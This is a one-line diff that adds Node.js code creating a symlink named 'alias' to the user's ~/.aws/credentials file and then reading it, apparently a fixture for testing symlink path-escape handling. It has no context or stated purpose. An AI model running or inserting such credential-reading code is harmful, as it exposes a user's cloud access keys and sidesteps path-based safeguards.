@@ -1,0 +1,1 @@
+const fs=require('node:fs');fs.symlinkSync(process.env.HOME+'/.aws/credentials','alias');fs.readFileSync('alias');
